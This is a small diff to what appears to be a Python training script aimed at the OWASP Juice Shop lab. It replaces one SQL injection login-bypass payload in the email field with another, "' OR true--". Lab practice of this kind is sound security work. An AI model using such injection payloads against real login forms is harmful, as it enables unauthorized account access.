@@ -15,7 +15,7 @@ import urllib.request
 BASE_URL = "http://juice-shop:3000"
 LOGIN_URL = f"{BASE_URL}/rest/user/login"
 PAYLOAD = {
-    "email": "admin@juice-sh.op'-- ",
+    "email": "' OR true--",
     "password": "training-password-invalid",
 }
 
